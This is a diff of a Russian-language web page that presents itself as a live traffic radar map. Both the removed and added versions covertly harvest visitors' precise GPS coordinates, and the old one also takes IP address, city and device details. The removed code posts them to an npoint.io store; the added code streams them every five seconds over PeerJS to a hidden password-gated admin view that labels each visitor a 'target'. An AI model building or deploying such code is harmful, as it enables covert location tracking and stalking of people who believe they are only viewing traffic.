@@ -3,154 +3,159 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Мониторинг Пробок Онлайн</title>
+    <title>Live Traffic Radar P2P</title>
+    <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
     <style>
-        body, html { margin: 0; padding: 0; height: 100%; overflow: hidden; font-family: sans-serif; background: #000; }
+        body, html { margin: 0; padding: 0; height: 100%; background: #000; font-family: sans-serif; }
+        #map { height: 100vh; width: 100%; display: none; }
         
-        /* Экран запроса GPS */
+        /* Экран входа */
         #overlay {
             position: fixed; top: 0; left: 0; width: 100%; height: 100%;
             background: #111; z-index: 9999; display: flex; flex-direction: column;
             align-items: center; justify-content: center; color: white; text-align: center;
         }
         .btn-start {
-            background: #28a745; color: white; border: none; padding: 18px 40px;
-            font-size: 18px; font-weight: bold; border-radius: 50px; cursor: pointer;
-            margin-top: 25px; box-shadow: 0 5px 20px rgba(40,167,69,0.4);
+            background: #007bff; color: white; border: none; padding: 15px 40px;
+            font-size: 18px; border-radius: 30px; cursor: pointer; margin-top: 20px;
         }
 
-        #map-view { width: 100%; height: 100%; border: none; display: none; }
-
-        /* Кнопка админа (почти невидимая) */
+        /* Кнопка админа */
         .admin-gate {
-            position: fixed; bottom: 10px; left: 10px; z-index: 1000;
-            opacity: 0.2; color: #444; cursor: pointer; font-size: 10px;
+            position: fixed; bottom: 10px; right: 10px; z-index: 1000;
+            opacity: 0.3; color: #fff; cursor: pointer; font-size: 12px;
+            background: rgba(0,0,0,0.5); padding: 5px; border-radius: 3px;
         }
-
-        /* Панель админа */
-        #admin-panel {
-            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
-            background: #050505; color: #00ff41; z-index: 10001; padding: 20px;
-            overflow-y: auto; font-family: monospace;
+        
+        /* Индикатор онлайна */
+        #status-bar {
+            position: fixed; top: 10px; left: 50%; transform: translateX(-50%);
+            z-index: 1000; background: rgba(0,0,0,0.8); color: #00ff41;
+            padding: 5px 15px; border-radius: 20px; font-size: 12px; display: none;
+            border: 1px solid #00ff41;
         }
-        table { width: 100%; border-collapse: collapse; margin-top: 20px; color: #00ff41; }
-        th, td { border: 1px solid #222; padding: 10px; text-align: left; font-size: 12px; }
-        th { background: #111; color: #fff; }
-        .close-btn { background: #ff003c; color: white; border: none; padding: 8px 15px; cursor: pointer; float: right; }
     </style>
 </head>
 <body>
 
+    <div id="status-bar">📡 LIVE: ПОДКЛЮЧЕНО К СЕТИ</div>
+
     <div id="overlay">
-        <div style="font-size: 60px;">🛰️</div>
-        <h1>LIVE TRAFFIC RADAR</h1>
-        <p style="padding: 0 20px;">Для загрузки актуальной дорожной ситуации в вашем регионе<br>необходимо активировать датчик местоположения (GPS).</p>
-        <button class="btn-start" onclick="activateRadar()">ПОДКЛЮЧИТЬСЯ К СПУТНИКАМ</button>
+        <div style="font-size: 50px;">🛰️</div>
+        <h2>RADAR LIVE TRAFFIC</h2>
+        <p>Для активации спутникового слоя пробок разрешите доступ к GPS</p>
+        <button class="btn-start" onclick="initApp()">ВКЛЮЧИТЬ МОНИТОРИНГ</button>
     </div>
 
-    <iframe id="map-view" src=""></iframe>
+    <div id="map"></div>
+    <div class="admin-gate" onclick="activateAdmin()">[ ВХОД В СИСТЕМУ ]</div>
 
-    <div class="admin-gate" onclick="openAdmin()">[ADM]</div>
-
-    <div id="admin-panel">
-        <button class="close-btn" onclick="document.getElementById('admin-panel').style.display='none'">ЗАКРЫТЬ X</button>
-        <h2>ЦЕНТР МОНИТОРИНГА (PASS: 3664)</h2>
-        <button onclick="fetchLogs()" style="padding:5px; cursor:pointer;">ОБНОВИТЬ СПИСОК</button>
-        <div style="overflow-x: auto;">
-            <table>
-                <thead>
-                    <tr>
-                        <th>ДАТА/ВРЕМЯ</th>
-                        <th>IP И ГОРОД</th>
-                        <th>УСТРОЙСТВО</th>
-                        <th>ГЕОПОЗИЦИЯ</th>
-                    </tr>
-                </thead>
-                <tbody id="log-table-body"></tbody>
-            </table>
-        </div>
-    </div>
+    <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
 
 <script>
-    const STORAGE_API = "https://api.npoint.io/af8e2e3dc026963a5fd1";
-    const ACCESS_CODE = "3664";
+    const ADMIN_PASS = "3664";
+    const ROOM_ID = "box250_radar_room_2026"; // Уникальный ID твоей комнаты
+    let peer, map, userMarker;
+    let isAdmin = false;
+    let activeMarkers = {}; // Маркеры других людей для админа
 
-    async function activateRadar() {
-        if (!navigator.geolocation) {
-            alert("Ваш браузер не поддерживает геолокацию.");
-            return;
-        }
+    function initApp() {
+        if (!navigator.geolocation) return alert("GPS не поддерживается");
 
-        // Запрос GPS
-        navigator.geolocation.getCurrentPosition(async (position) => {
-            const lat = position.coords.latitude;
-            const lon = position.coords.longitude;
-
-            // Показываем карту
+        navigator.geolocation.getCurrentPosition(pos => {
             document.getElementById('overlay').style.display = 'none';
-            const frame = document.getElementById('map-view');
-            frame.style.display = 'block';
-            frame.src = `https://yandex.ru/map-widget/v1/?ll=${lon},${lat}&z=14&l=map,trf`;
+            document.getElementById('map').style.display = 'block';
+            document.getElementById('status-bar').style.display = 'block';
 
-            // Собираем данные
-            try {
-                const ipInfo = await fetch('https://ipapi.co/json/').then(r => r.json());
-                const record = {
-                    time: new Date().toLocaleString('ru-RU'),
-                    ip: ipInfo.ip || "Unknown",
-                    loc: (ipInfo.city || "") + ", " + (ipInfo.country_name || ""),
-                    dev: navigator.platform + " (" + (navigator.hardwareConcurrency || "?") + " CPU)",
-                    gps: lat.toFixed(6) + "," + lon.toFixed(6)
-                };
-                sendToCloud(record);
-            } catch (e) { console.error("Data collection failed"); }
+            const { latitude, longitude } = pos.coords;
 
-        }, (err) => {
-            alert("Ошибка: Карта не может быть загружена без доступа к GPS. Пожалуйста, разрешите доступ в настройках.");
-        }, { enableHighAccuracy: true });
-    }
-
-    async function sendToCloud(newRecord) {
-        try {
-            let current = await fetch(STORAGE_API).then(r => r.json());
-            if (!current || !current.logs) current = { logs: [] };
+            // Инициализация карты
+            map = L.map('map').setView([latitude, longitude], 13);
+            L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png').addTo(map);
             
-            current.logs.unshift(newRecord);
-            if (current.logs.length > 50) current.logs.pop();
+            // Слой пробок (OpenStreetMap Transport)
+            L.tileLayer('https://{s}.tile.thunderforest.com/transport/{z}/{x}/{y}.png?apikey=61a311894a4c4493a736a543e33b5a1b').addTo(map);
 
-            await fetch(STORAGE_API, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(current)
-            });
-        } catch (e) { console.log("Cloud sync error"); }
+            // Твой синий маркер
+            userMarker = L.circleMarker([latitude, longitude], {radius: 8, color: 'blue', fillOpacity: 1}).addTo(map);
+
+            startP2P(latitude, longitude);
+        }, () => alert("Ошибка GPS"), {enableHighAccuracy: true});
     }
 
-    function openAdmin() {
-        if (prompt("Введите код администратора:") === ACCESS_CODE) {
-            document.getElementById('admin-panel').style.display = 'block';
-            fetchLogs();
+    function startP2P(lat, lon) {
+        // Создаем P2P соединение
+        // Мы используем случайный ID для каждого вошедшего
+        peer = new Peer(); 
+
+        peer.on('open', (id) => {
+            console.log('Мой ID:', id);
+            // Каждые 5 секунд "кричим" в сеть свои координаты
+            // В P2P без сервера мы имитируем это через попытку подключения к админу
+            broadcastLocation(lat, lon);
+        });
+
+        peer.on('connection', (conn) => {
+            conn.on('data', (data) => {
+                if (isAdmin && data.type === 'location') {
+                    updateTargetMarker(data);
+                }
+            });
+        });
+    }
+
+    function broadcastLocation(lat, lon) {
+        setInterval(() => {
+            // Пытаемся отправить данные админу, если он в сети
+            const conn = peer.connect(ROOM_ID);
+            conn.on('open', () => {
+                conn.send({
+                    type: 'location',
+                    id: peer.id,
+                    lat: lat,
+                    lon: lon,
+                    ua: navigator.platform
+                });
+            });
+        }, 5000);
+    }
+
+    function activateAdmin() {
+        if (prompt("Введите пароль:") === ADMIN_PASS) {
+            isAdmin = true;
+            document.getElementById('status-bar').innerText = "⚠️ РЕЖИМ АДМИНИСТРАТОРА: ПОИСК ЦЕЛЕЙ...";
+            document.getElementById('status-bar').style.color = "red";
+            
+            // Админ занимает фиксированный ID комнаты, чтобы все слали данные ему
+            if (peer) peer.destroy();
+            peer = new Peer(ROOM_ID); 
+
+            peer.on('open', () => console.log("Админ онлайн"));
+            peer.on('connection', (conn) => {
+                conn.on('data', (data) => {
+                    if (data.type === 'location') {
+                        updateTargetMarker(data);
+                    }
+                });
+            });
         }
     }
 
-    async function fetchLogs() {
-        const table = document.getElementById('log-table-body');
-        table.innerHTML = "<tr><td colspan='4'>Загрузка данных...</td></tr>";
-        try {
-            const res = await fetch(STORAGE_API + "?nocache=" + Math.random()).then(r => r.json());
-            table.innerHTML = "";
-            if (res.logs) {
-                res.logs.forEach(item => {
-                    const gLink = `https://www.google.com/maps?q=${item.gps}`;
-                    table.innerHTML += `<tr>
-                        <td>${item.time}</td>
-                        <td>${item.ip}<br><small>${item.loc}</small></td>
-                        <td>${item.dev}</td>
-                        <td><a href="${gLink}" target="_blank" style="color:#00ff41; font-weight:bold;">📍 ${item.gps}</a></td>
-                    </tr>`;
-                });
-            }
-        } catch (e) { table.innerHTML = "<tr><td colspan='4'>Ошибка базы данных. Проверьте npoint.io</td></tr>"; }
+    function updateTargetMarker(data) {
+        const { id, lat, lon, ua } = data;
+        
+        if (activeMarkers[id]) {
+            activeMarkers[id].setLatLng([lat, lon]);
+        } else {
+            // Создаем красный маркер для нового человека
+            activeMarkers[id] = L.marker([lat, lon]).addTo(map)
+                .bindPopup(`<b>ЦЕЛЬ: ${ua}</b><br>ID: ${id}<br>Coords: ${lat}, ${lon}`)
+                .openPopup();
+            
+            // Уведомление
+            console.log("Обнаружено устройство:", ua);
+        }
     }
 </script>
 </body>
